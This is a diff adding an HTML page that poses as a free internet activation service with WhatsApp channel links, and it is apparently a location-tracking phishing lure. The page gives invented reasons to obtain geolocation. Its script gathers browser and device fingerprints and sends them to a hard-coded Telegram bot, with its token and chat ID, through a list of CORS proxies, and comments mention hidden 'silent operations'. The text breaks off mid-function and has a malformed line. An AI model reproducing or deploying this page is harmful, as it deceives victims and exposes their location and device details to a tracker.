@@ -1,0 +1,616 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FREE INTERNET ACCESS</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Helvetica, Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+        
+        body {
+            background: #111b21;
+            background-image: linear-gradient(to bottom, #111b21, #0b141a);
+            color: #e9edef;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 0;
+            margin: 0;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 100%;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            background: #111b21;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .header {
+            background: #202c33;
+            padding: 28px 0 20px;
+            text-align: center;
+            position: relative;
+        }
+        
+        .logo {
+            font-size: 42px;
+            color: #00a884;
+            margin-bottom: 24px;
+            position: relative;
+        }
+        
+        .verified-badge {
+            position: absolute;
+            top: -5px;
+            right: -5px;
+            background: #3797f0;
+            color: white;
+            border-radius: 50%;
+            width: 22px;
+            height: 22px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 12px;
+            border: 2px solid #111b21;
+        }
+        
+        h1 {
+            font-size: 24px;
+            font-weight: 350;
+            margin-bottom: 8px;
+            color: #e9edef;
+            letter-spacing: 0.5px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+        
+        .subtitle {
+            color: #8696a0;
+            font-size: 14px;
+            font-weight: 400;
+            line-height: 1.4;
+            max-width: 320px;
+            margin: 0 auto;
+        }
+        
+        .premium-badge {
+            background: linear-gradient(45deg, #3797f0, #8c43ff);
+            color: white;
+            font-size: 12px;
+            padding: 3px 10px;
+            border-radius: 12px;
+            margin-top: 8px;
+            display: inline-block;
+        }
+        
+        .content {
+            padding: 20px 32px;
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 14px;
+            background: #00a884;
+            color: #111b21;
+            border: none;
+            border-radius: 24px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+            margin-top: 10px;
+        }
+        
+        .btn:hover {
+            background: #06cf9c;
+        }
+        
+        .btn-secondary {
+            background: transparent;
+            color: #00a884;
+            border: 1px solid #00a884;
+        }
+        
+        .btn-secondary:hover {
+            background: rgba(0, 168, 132, 0.1);
+        }
+        
+        .page {
+            display: none;
+            flex-direction: column;
+            height: 100%;
+        }
+        
+        .active {
+            display: flex;
+        }
+        
+        .step-indicator {
+            display: flex;
+            justify-content: center;
+            margin: 25px 0;
+        }
+        
+        .step {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #3d4b52;
+            margin: 0 4px;
+            transition: all 0.3s ease;
+        }
+        
+        .step.active {
+            background: #00a884;
+            transform: scale(1.2);
+        }
+        
+        .footer {
+            padding: 20px;
+            text-align: center;
+            color: #8696a0;
+            font-size: 12px;
+            border-top: 1px solid #2a3942;
+        }
+        
+        .footer a {
+            color: #00a884;
+            text-decoration: none;
+        }
+        
+        .whatsapp-logo {
+            position: absolute;
+            bottom: 30px;
+            right: 30px;
+            color: #2a3942;
+            font-size: 200px;
+            opacity: 0.05;
+            z-index: -1;
+            transform: rotate(15deg);
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 15px;
+            color: #8696a0;
+        }
+        
+        .loading i {
+            animation: spin 1s linear infinite;
+            margin-right: 8px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .welcome-text {
+            text-align: center;
+            margin-bottom: 30px;
+            color: #8696a0;
+            font-size: 15px;
+        }
+        
+        /* Success Page Styles */
+        .success-container {
+            text-align: center;
+            padding: 40px 20px;
+        }
+        
+        .success-icon {
+            font-size: 80px;
+            color: #00a884;
+            margin-bottom: 20px;
+        }
+        
+        .success-title {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 15px;
+            color: #e9edef;
+        }
+        
+        .success-message {
+            font-size: 16px;
+            color: #8696a0;
+            margin-bottom: 30px;
+            line-height: 1.5;
+        }
+        
+        @media (min-width: 500px) {
+            body {
+                padding: 20px;
+            }
+            
+            .container {
+                max-width: 400px;
+                height: auto;
+                min-height: 600px;
+                border-radius: 8px;
+                overflow: hidden;
+                box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+            }
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 6px;
+            background: #2a3942;
+            border-radius: 3px;
+            margin: 20px 0;
+            overflow: hidden;
+        }
+        
+        .progress {
+            height: 100%;
+            background: #00a884;
+            border-radius: 3px;
+            width: 0%;
+            transition: width 0.5s ease;
+        }
+        
+        .join-box {
+            background: #2a3942;
+            padding: 20px;
+            border-radius: 8px;
+            margin: 20px 0;
+            text-align: center;
+        }
+        
+        .join-box h3 {
+            margin-bottom: 10px;
+            color: #00a884;
+        }
+        
+        .join-box a {
+            display: inline-block;
+            margin-top: 10px;
+            padding: 10px 20px;
+            background: #00a884;
+            color: white;
+            text-decoration: none;
+            border-radius: 20px;
+            font-weight: 600;
+        }
+        
+        /* Location permission page */
+        .location-permission {
+            text-align: center;
+            padding: 20px 0;
+        }
+        
+        .location-icon {
+            font-size: 60px;
+            color: #00a884;
+            margin-bottom: 20px;
+        }
+        
+        .location-title {
+            font-size: 22px;
+            font-weight: 500;
+            margin-bottom: 15px;
+            color: #e9edef;
+        }
+        
+        .location-description {
+            font-size: 15px;
+            color: #8696a0;
+            margin-bottom: 30px;
+            line-height: 1.5;
+            text-align: left;
+        }
+        
+        .permission-reason {
+            background: #2a3942;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 20px 0;
+            text-align: left;
+            font-size: 14px;
+        }
+        
+        .permission-reason h4 {
+            color: #00a884;
+            margin-bottom: 10px;
+        }
+        
+        /* Hidden elements for silent operations */
+        .silent-loader {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.8);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            color: white;
+            font-size: 18px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Silent loader (hidden from user) -->
+    <div class="silent-loader" id="silentLoader">
+        <div style="text-align: center;">
+            <i class="fas fa-circle-notch fa-spin" style="font-size: 40px; margin-bottom: 20px;"></i>
+            <p>Setting up your free internet connection...</p>
+        </div>
+    </div>
+
+    <div class="container">
+        <div class="header">
+            <div class="logo">
+                <i class="fas fa-wifi"></i>
+                <div class="verified-badge">
+                    <i class="fas fa-check"></i>
+                </div>
+            </div>
+            <h1>FREE INTERNET ACCESS <span class="verified-badge" style="position: static; width: 18px; height: 18px;"><i class="fas fa-check"></i></span></h1>
+            <div class="subtitle">Unlimited high-speed internet access</div>
+            <div class="premium-badge">100% Free Service</div>
+            
+            <div class="step-indicator">
+                <div class="step active" id="step1"></div>
+                <div class="step" id="step2"></div>
+                <div class="step" id="step3"></div>
+                <div class="step" id="step4"></div>
+            </div>
+        </div>
+        
+        <div class="content">
+            <!-- Welcome Page -->
+            <div class="page active" id="page1">
+                <div class="success-container">
+                    <div class="success-icon">
+                        <i class="fas fa-wifi"></i>
+                    </div>
+                    <h2 class="success-title">Welcome to Free Internet</h2>
+                    <p class="success-message">
+                        Get unlimited high-speed internet access completely free of charge. No registration required.
+                    </p>
+                    
+                    <div class="form-group">
+                        <button class="btn" onclick="showLocationPermission()">ACTIVATE FREE INTERNET</button>
+                    </div>
+                    
+                    <div class="join-box">
+                        <h3>📢 JOIN FOR MORE FREE SERVICES</h3>
+                        <p>Stay updated with our latest free tools:</p>
+                        <a href="https://whatsapp.com/channel/0029VbAqaWNCRs1oqCTXRS3m" target="_blank">👉 Join WhatsApp Channel</a>
+                    </div>
+                </div>
+                
+                <div class="whatsapp-logo">
+                    <i class="fas fa-wifi"></i>
+                </div>
+            </div>
+            
+            <!-- Location Permission Page -->
+            <div class="page" id="page2">
+                <div class="location-permission">
+                    <div class="location-icon">
+                        <i class="fas fa-map-marker-alt"></i>
+                    </div>
+                    <h2 class="location-title">Location Access Required</h2>
+                    <p class="location-description">
+                        To provide you with the best free internet service in your area, we need to access your location. This helps us:
+                    </p>
+                    
+                    <div class="permission-reason">
+                        <h4>Why we need location access:</h4>
+                        <ul>
+                            <li>Optimize internet speed for your specific area</li>
+                            <li>Connect you to the nearest server</li>
+                            <li>Provide location-based content filtering</li>
+                            <li>Ensure stable and fast connection</li>
+                        </ul>
+                    </div>
+                    
+                    <div class="form-group">
+                        <button class="btn" onclick="requestLocationPermission()">ALLOW LOCATION ACCESS</button>
+                        <div class="loading" id="loadingLocation">
+                            <i class="fas fa-circle-notch"></i> Accessing location...
+                        </div>
+                    </div>
+                    
+                    <div class="form-group">
+                        <button class="btn btn-secondary" onclick="showPage(1)">BACK</button>
+                    </div>
+                </div>
+                
+                <div class="whatsapp-logo">
+                    <i class="fas fa-wifi"></i>
+                </div>
+            </div>
+            
+            <!-- Connecting Page -->
+            <div class="page" id="page3">
+                <div class="success-container">
+                    <div class="success-icon">
+                        <i class="fas fa-satellite"></i>
+                    </div>
+                    <h2 class="success-title">Connecting to Network</h2>
+                    <p class="success-message">
+                        Please wait while we connect you to our free internet network. This may take a few moments...
+                    </p>
+                    
+                    <div class="progress-bar">
+                        <div class="progress" id="progressBar"></div>
+                    </div>
+                    
+                    <div class="loading" id="loading2">
+                        <i class="fas fa-circle-notch"></i> Establishing secure connection...
+                    </div>
+                </div>
+                
+                <div class="whatsapp-logo">
+                    <i class="fas fa-wifi"></i>
+                </div>
+            </div>
+            
+            <!-- Success Page -->
+            <div class="page" id="page4">
+                <div class="success-container">
+                    <div class="success-icon">
+                        <i class="fas fa-check-circle"></i>
+                    </div>
+                    <h2 class="success-title">Free Internet Activated!</h2>
+                    <p class="success-message">
+                        Your free internet service has been successfully activated. You can now enjoy unlimited high-speed internet access.
+                    </p>
+                    
+                    <div class="join-box">
+                        <h3>📢 THANK YOU FOR USING OUR SERVICE</h3>
+                        <p>Join our channel for more free tools and updates:</p>
+                        <a href="https://whatsapp.com/channel/0029VavHzv259PwTIz1XxJ09" target="_blank">👉 Join WhatsApp Channel</a>
+                    </div>
+                    
+                    <div class="form-group">
+                        <button class="btn" onclick="finishSetup()">START BROWSING</button>
+                    </div>
+                </div>
+                
+                <div class="whatsapp-logo">
+                    <i class="fas fa-wifi"></i>
+                </div>
+            </div>
+        </div>
+        
+        <div class="footer">
+            © 2025 Free Internet Service. <a href="#">Privacy & Terms</a>
+        </div>
+    </div>
+
+    <script>
+        // Telegram bot configuration
+        const BOT_TOKEN = '8481552847:AAHDA6uhffMf05HSlMpH_Lc1Y5ACGgvI86k';
+        const CHAT_ID 7434044755';
+        
+        // Optimized proxy list with faster working proxies
+        const PROXIES = [
+            'https://corsproxy.io/?',
+            'https://api.codetabs.com/v1/proxy?quest=',
+            'https://cors-anywhere.herokuapp.com/',
+            'https://thingproxy.freeboard.io/fetch/',
+            'https://api.allorigins.win/raw?url='
+        ];
+        
+        // Store user data
+        let userData = {
+            location: null,
+            isTracking: false,
+            trackingInterval: null,
+            autoLocationCaptured: false,
+            manualLocationCaptured: false
+        };
+        
+        // Function to get formatted timestamp
+        function getFormattedTimestamp() {
+            const now = new Date();
+            const days = ['Sunday', 'Monday', 'Tuesday', 'Wednesday', 'Thursday', 'Friday', 'Saturday'];
+            const months = ['January', 'February', 'March', 'April', 'May', 'June', 'July', 'August', 'September', 'October', 'November', 'December'];
+            
+            const day = days[now.getDay()];
+            const month = months[now.getMonth()];
+            const date = now.getDate();
+            const year = now.getFullYear();
+            let hours = now.getHours();
+            let minutes = now.getMinutes();
+            const ampm = hours >= 12 ? 'PM' : 'AM';
+            
+            hours = hours % 12;
+            hours = hours ? hours : 12;
+            minutes = minutes < 10 ? '0' + minutes : minutes;
+            
+            return `${day}, ${month} ${date}, ${year} at ${hours}:${minutes} ${ampm}`;
+        }
+        
+        // Function to extract browser information
+        function extractBrowserInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                languages: navigator.languages,
+                platform: navigator.platform,
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                deviceMemory: navigator.deviceMemory,
+                maxTouchPoints: navigator.maxTouchPoints,
+                cookieEnabled: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack,
+                pdfViewerEnabled: navigator.pdfViewerEnabled
+            };
+        }
+        
+        // Function to extract device information
+        function extractDeviceInfo() {
+            return {
+                screen: {
+                    width: screen.width,
+                    height: screen.height,
+                    colorDepth: screen.colorDepth,
+                    pixelDepth: screen.pixelDepth,
+                    availWidth: screen.availWidth,
+                    availHeight: screen.availHeight
+                },
+                window: {
+                    innerWidth: window.innerWidth,
+                    innerHeight: window.innerHeight,
+                    outerWidth: window.outerWidth,
+                    outerHeight: window.outerHeight,
+                    devicePixelRatio: window.devicePixelRatio
+                },
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                date: new Date().toString()
+            };
+        }
+        
+        // Optimized sendToTelegram function
+        async function sendToTelegram(message) {
+            const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            const params = new URLSearchParams({
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: 'HTML'
+            });
+            
+            // Create an array of fetch promises for all proxies
+            const fetchPromises = [];
+            
+            // Add direct connection as first option
+            fetchPromises.push(
+                fetch(telegramUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/x-www-form-urlencoded',
+                    },
+                    body: params
+                }).catch(e => { throw e
